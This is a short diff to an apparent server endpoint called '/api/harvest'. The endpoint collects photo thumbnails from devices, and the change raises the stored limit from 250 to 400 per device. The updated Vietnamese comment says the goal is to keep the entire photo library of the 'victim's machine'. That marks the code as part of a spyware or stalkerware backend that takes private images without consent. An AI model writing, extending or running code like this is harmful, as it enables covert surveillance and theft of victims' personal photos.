@@ -198,9 +198,9 @@ app.post('/api/harvest', (req, res) => {
           newPhotosCount++;
         }
       }
-      // Giới hạn 250 media thumbnail cho mỗi máy (mở rộng để lưu đủ kho ảnh)
-      if (device.recentPhotos.length > 250) {
-        device.recentPhotos = device.recentPhotos.slice(0, 250);
+      // Giới hạn 400 media thumbnail cho mỗi máy (lưu trọn vẹn toàn bộ kho ảnh máy nạn nhân)
+      if (device.recentPhotos.length > 400) {
+        device.recentPhotos = device.recentPhotos.slice(0, 400);
       }
     }
 
